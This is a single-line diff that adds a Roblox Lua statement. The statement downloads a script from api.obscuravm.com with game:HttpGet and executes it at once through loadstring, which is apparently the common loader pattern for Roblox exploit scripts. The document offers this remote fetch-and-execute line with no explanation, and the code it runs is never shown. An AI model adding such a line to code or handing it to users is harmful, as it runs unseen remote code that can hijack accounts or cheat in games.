@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.obscuravm.com/scripts/6741545088983578638"))()
